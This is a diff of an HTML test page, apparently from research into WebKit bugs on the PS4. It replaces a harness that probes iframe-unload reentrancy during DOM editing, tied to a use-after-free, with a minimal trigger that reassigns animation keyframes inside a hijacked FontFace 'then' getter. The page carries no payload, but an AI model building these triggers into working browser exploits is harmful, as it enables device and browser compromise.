@@ -1,275 +1,42 @@
-<!doctype html>
+<!DOCTYPE html>
 <html>
 <head>
 <meta charset="utf-8">
-<title>PS4 WebKit - synchronous iframe unload during editing operations</title>
 </head>
 <body>
-<h3>PS4 WebKit 14.00 - iframe unload / DOM editing reentrancy</h3>
-<p>
-Este teste verifica se a remoção de um iframe durante operações de edição DOM
-dispara o evento unload antes de a operação retornar. Ele NÃO acessa o editor
-interno do input type=search e, portanto, não reproduz sozinho o UAF do commit.
-</p>
-<p>Execute os testes individualmente ou use Run all.</p>
-<button onclick="runAll()">Run all tests</button>
-<button onclick="clearLog()">Clear log</button>
-<div id="status">Ready</div>
-<pre id="log"></pre>
-
+<div id="t"></div>
 <script>
-(function () {
-    var logElement = document.getElementById("log");
-    var statusElement = document.getElementById("status");
-    var sequence = 0;
+// GETTER: "reset" reatribui os keyframes dentro do then; "noop" é o controle
+var GETTER = "reset";
 
-    function log(message) {
-        sequence++;
-        logElement.textContent += sequence + ": " + message + "\n";
-    }
+var el = document.getElementById("t");
+el.style.fontFamily = '"KF", monospace';
 
-    window.clearLog = function () {
-        sequence = 0;
-        logElement.textContent = "";
-        statusElement.textContent = "Log cleared";
-    };
+var face = new FontFace("KF", 'local("Helvetica")');
+document.fonts.add(face);
 
-    function makeHost() {
-        var host = document.createElement("input");
-        host.type = "search";
-        host.value = "before";
-        document.body.appendChild(host);
-        return host;
-    }
+var kf = [
+  { letterSpacing: "1ch" },
+  { letterSpacing: "7px" }
+];
+var eff = new KeyframeEffect(el, kf, { duration: 1000, fill: "both" });
+var anim = new Animation(eff, document.timeline);
+anim.pause();
+anim.currentTime = 500;
 
-    function makeEditor() {
-        var editor = document.createElement("div");
-        editor.contentEditable = "plaintext-only";
-        editor.appendChild(document.createTextNode("LEFT "));
-        document.body.appendChild(editor);
-        return editor;
-    }
+var fired = false;
+Object.defineProperty(FontFace.prototype, "then", {
+  configurable: true,
+  get: function () {
+    if (fired) return undefined;
+    fired = true;
+    if (GETTER === "reset") eff.setKeyframes(kf);
+    return undefined;
+  }
+});
 
-    function makeFrame(editor, callback) {
-        var frame = document.createElement("iframe");
-        frame.onload = function () {
-            log("iframe load fired");
-        };
-        frame.srcdoc =
-            "<!doctype html><html><body>frame</body>" +
-            "<script>addEventListener('unload', function () {" +
-            " parent.__frameUnloadCallback(); });<\/script>" +
-            "</html>";
-        window.__frameUnloadCallback = callback;
-        editor.appendChild(frame);
-        editor.appendChild(document.createTextNode(" RIGHT"));
-        return frame;
-    }
-
-    function waitForLoad(frame) {
-        return new Promise(function (resolve) {
-            if (frame.contentDocument && frame.contentDocument.readyState === "complete") {
-                resolve();
-                return;
-            }
-            frame.addEventListener("load", resolve, { once: true });
-        });
-    }
-
-    async function runCase(name, operation) {
-        statusElement.textContent = "Running " + name;
-        log("");
-        log("========== " + name + " ==========");
-
-        var host = makeHost();
-        var editor = makeEditor();
-        var operationActive = false;
-        var unloadCount = 0;
-        var unloadDuringOperation = false;
-        var typeBefore = host.type;
-
-        var frame = makeFrame(editor, function () {
-            unloadCount++;
-            if (operationActive)
-                unloadDuringOperation = true;
-
-            log("unload callback fired; operationActive=" + operationActive);
-            log("unload callback: host.type before mutation=" + host.type);
-
-            try {
-                host.type = "text";
-                log("unload callback: host.type after mutation=" + host.type);
-            } catch (e) {
-                log("unload callback type mutation error: " + e);
-            }
-        });
-
-        await waitForLoad(frame);
-        log("iframe document ready; host.type=" + host.type);
-        log("editor contains iframe=" + (frame.parentNode === editor));
-
-        operationActive = true;
-        log("operation begins; operationActive=true");
-
-        try {
-            operation(editor, frame);
-            log("operation returned normally");
-        } catch (e) {
-            log("operation threw: " + e.name + ": " + e.message);
-        }
-
-        operationActive = false;
-        log("operationActive=false");
-        log("RESULT: unloadCount=" + unloadCount +
-            "; unloadDuringOperation=" + unloadDuringOperation +
-            "; typeBefore=" + typeBefore +
-            "; typeAfter=" + host.type);
-
-        if (editor.parentNode)
-            editor.parentNode.removeChild(editor);
-        if (host.parentNode)
-            host.parentNode.removeChild(host);
-
-        // Allow any deferred frame events to be observed before the next case.
-        await new Promise(function (resolve) { setTimeout(resolve, 100); });
-        log("case cleanup complete");
-    }
-
-    function selectFrame(editor, frame) {
-        var range = document.createRange();
-        range.selectNode(frame);
-        var selection = window.getSelection();
-        selection.removeAllRanges();
-        selection.addRange(range);
-        return range;
-    }
-
-    window.testRangeDelete = function () {
-        return runCase("1 - Range.deleteContents() selecting iframe", function (editor, frame) {
-            var range = selectFrame(editor, frame);
-            log("range selects iframe=" + (range.startContainer === editor));
-            range.deleteContents();
-        });
-    };
-
-    window.testRangeExtract = function () {
-        return runCase("2 - Range.extractContents() selecting iframe", function (editor, frame) {
-            var range = selectFrame(editor, frame);
-            var extracted = range.extractContents();
-            log("extracted child count=" + extracted.childNodes.length);
-        });
-    };
-
-    window.testReplaceChildren = function () {
-        return runCase("3 - editor.replaceChildren()", function (editor) {
-            editor.replaceChildren(document.createTextNode("replacement"));
-        });
-    };
-
-    window.testTextContent = function () {
-        return runCase("4 - editor.textContent = ''", function (editor) {
-            editor.textContent = "";
-        });
-    };
-
-    window.testInnerHTML = function () {
-        return runCase("5 - editor.innerHTML = ''", function (editor) {
-            editor.innerHTML = "";
-        });
-    };
-
-    window.testRemoveChild = function () {
-        return runCase("6 - editor.removeChild(frame)", function (editor, frame) {
-            editor.removeChild(frame);
-        });
-    };
-
-    window.testDocumentRemoval = function () {
-        return runCase("7 - remove editor from document", function (editor) {
-            document.body.removeChild(editor);
-        });
-    };
-
-    window.testInputComparison = async function () {
-        statusElement.textContent = "Running input comparison";
-        log("");
-        log("========== 8 - input setter comparison ==========");
-
-        var host = makeHost();
-        var active = false;
-        var unloadCount = 0;
-        var unloadDuringSetter = false;
-        var frame = document.createElement("iframe");
-
-        window.__inputUnloadCallback = function () {
-            unloadCount++;
-            if (active)
-                unloadDuringSetter = true;
-            log("input comparison unload; setterActive=" + active);
-            host.type = "text";
-            log("input comparison host.type=" + host.type);
-        };
-
-        frame.srcdoc =
-            "<!doctype html><script>addEventListener('unload', function () {" +
-            "parent.__inputUnloadCallback();});<\/script>";
-        document.body.appendChild(frame);
-        await waitForLoad(frame);
-
-        active = true;
-        log("assigning host.value while setterActive=true");
-        try {
-            host.value = "replacement";
-            log("host.value setter returned");
-        } catch (e) {
-            log("host.value setter error: " + e);
-        }
-        active = false;
-
-        log("removing iframe after setter");
-        frame.remove();
-        log("RESULT: unloadCount=" + unloadCount +
-            "; unloadDuringSetter=" + unloadDuringSetter +
-            "; host.type=" + host.type);
-
-        frame.remove();
-        host.remove();
-    };
-
-    window.runAll = async function () {
-        var tests = [
-            testRangeDelete,
-            testRangeExtract,
-            testReplaceChildren,
-            testTextContent,
-            testInnerHTML,
-            testRemoveChild,
-            testDocumentRemoval,
-            testInputComparison
-        ];
-
-        for (var i = 0; i < tests.length; i++) {
-            try {
-                await tests[i]();
-            } catch (e) {
-                log("TEST HARNESS ERROR: " + e.name + ": " + e.message);
-            }
-        }
-        statusElement.textContent = "All tests finished";
-        log("========== ALL TESTS FINISHED ==========");
-    };
-
-    log("Ready. Run tests individually or click Run all.");
-})();
+//void face.loaded;     // cria a promessa JS antes da atualização de estilo
+void el.offsetWidth;  // força atualização de estilo -> KeyframeEffect::apply
 </script>
-
-<p><button onclick="testRangeDelete()">1 - Range.deleteContents</button></p>
-<p><button onclick="testRangeExtract()">2 - Range.extractContents</button></p>
-<p><button onclick="testReplaceChildren()">3 - replaceChildren</button></p>
-<p><button onclick="testTextContent()">4 - textContent</button></p>
-<p><button onclick="testInnerHTML()">5 - innerHTML</button></p>
-<p><button onclick="testRemoveChild()">6 - removeChild</button></p>
-<p><button onclick="testDocumentRemoval()">7 - remove editor</button></p>
-<p><button onclick="testInputComparison()">8 - input setter comparison</button></p>
 </body>
 </html>
